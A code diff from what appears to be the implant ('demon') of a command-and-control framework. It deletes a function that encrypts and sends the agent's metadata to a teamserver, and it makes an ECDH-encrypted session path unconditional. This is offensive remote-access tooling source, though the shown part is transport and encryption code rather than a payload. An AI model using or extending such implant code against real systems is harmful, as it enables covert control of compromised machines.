@@ -10,9 +10,7 @@
 #define AES256 1
 #include <crypt/AesCrypt.h>
 
-#ifdef ARCHON_ECDH_MODE
 #include <crypt/EcdhInit.h>
-#endif
 
 VOID Int64ToBuffer( PUCHAR Buffer, UINT64 Value )
 {
@@ -270,77 +268,6 @@ static VOID AdvanceIvByBlocks( PUINT8 Iv, UINT64 Blocks )
     Iv[14] = (UINT8)( NewLo >>  8 ); Iv[15] = (UINT8)( NewLo       );
 }
 
-// used to send the demon's metadata
-BOOL PackageTransmitNow(
-    _Inout_ PPACKAGE Package,
-    OUT    PVOID*   Response,
-    OUT    PSIZE_T  Size
-) {
-    AESCTX AesCtx   = { 0 };
-    UINT8  OffsetIv[ AES_BLOCKLEN ];
-    BOOL   Success  = FALSE;
-    UINT32 Padding  = 0;
-
-    if ( Package )
-    {
-        if ( ! Package->Buffer ) {
-            PUTS_DONT_SEND( "Package->Buffer is empty" )
-            return FALSE;
-        }
-
-        // writes package length to buffer
-        Int32ToBuffer( Package->Buffer, Package->Length - sizeof( UINT32 ) );
-
-        if ( Package->Encrypt )
-        {
-            Padding = sizeof( UINT32 ) + sizeof( UINT32 ) + sizeof( UINT32 ) + sizeof( UINT32 ) + sizeof( UINT32 );
-
-            /* only add these on init or key exchange */
-            if ( Package->CommandID == DEMON_INITIALIZE ) {
-                Padding += 32 + 16;
-            }
-
-            /* Monotonic CTR: seek to the accumulated global block offset so
-             * each packet uses a unique, non-overlapping keystream region.
-             * DEMON_INITIALIZE is always at offset 0 (the teamserver decrypts
-             * it from offset 0 using the raw key/IV from the plaintext prefix). */
-            MemCopy( OffsetIv, Instance->Config.AES.IV, AES_BLOCKLEN );
-            AdvanceIvByBlocks( OffsetIv, Instance->Config.AES.CtrBlockOffset );
-
-            AesInit( &AesCtx, Instance->Config.AES.Key, OffsetIv );
-            AesXCryptBuffer( &AesCtx, Package->Buffer + Padding, Package->Length - Padding );
-        }
-
-        if ( TransportSend( Package->Buffer, Package->Length, Response, Size ) ) {
-            Success = TRUE;
-        } else {
-            PUTS_DONT_SEND("TransportSend failed!")
-        }
-
-        /* Advance the global CTR block offset after a successful send so the
-         * next packet starts at the correct keystream position.  Skip this for
-         * DEMON_INITIALIZE: the teamserver always decrypts INIT at block 0 and
-         * registers the agent with ctr_block_offset = 0. */
-        if ( Success && Package->Encrypt && Package->CommandID != DEMON_INITIALIZE ) {
-            Instance->Config.AES.CtrBlockOffset +=
-                ( (SIZE_T)( Package->Length - Padding ) + AES_BLOCKLEN - 1 ) / AES_BLOCKLEN;
-        }
-
-        if ( Package->Destroy ) {
-            PackageDestroy( Package ); Package = NULL;
-        } else if ( Package->Encrypt ) {
-            /* Re-init with the same OffsetIv to restore the plaintext buffer. */
-            AesInit( &AesCtx, Instance->Config.AES.Key, OffsetIv );
-            AesXCryptBuffer( &AesCtx, Package->Buffer + Padding, Package->Length - Padding );
-        }
-    } else {
-        PUTS_DONT_SEND( "Package is empty" )
-        Success = FALSE;
-    }
-
-    return Success;
-}
-
 // don't transmit right away, simply store the package. Will be sent when PackageTransmitAll is called
 VOID PackageTransmit(
     IN PPACKAGE Package
@@ -413,7 +340,6 @@ BOOL PackageTransmitAll(
         return TRUE;
 #endif
 
-#ifdef ARCHON_ECDH_MODE
     /* ECDH session path: build a DemonMessage (all fields little-endian) from the
      * queued packages, seal it as an ECDH session packet, and decrypt the response.
      * This path completely replaces the AES-CTR GET_JOB path when ECDH is active. */
@@ -542,7 +468,6 @@ BOOL PackageTransmitAll(
 
         return ecdh_ok;
     }
-#endif
 
     Package = PackageCreateWithMetaData( DEMON_COMMAND_GET_JOB );
 
@@ -599,8 +524,7 @@ BOOL PackageTransmitAll(
 
     /* Advance the global CTR block offset after a successful send.
      * Skip for DEMON_INITIALIZE: the teamserver always decrypts INIT at block 0
-     * and registers the agent with ctr_block_offset = 0, consistent with
-     * the guard in PackageTransmitNow. */
+     * and registers the agent with ctr_block_offset = 0. */
     if ( Success && Package->CommandID != DEMON_INITIALIZE ) {
         Instance->Config.AES.CtrBlockOffset +=
             ( (SIZE_T)( Package->Length - Padding ) + AES_BLOCKLEN - 1 ) / AES_BLOCKLEN;
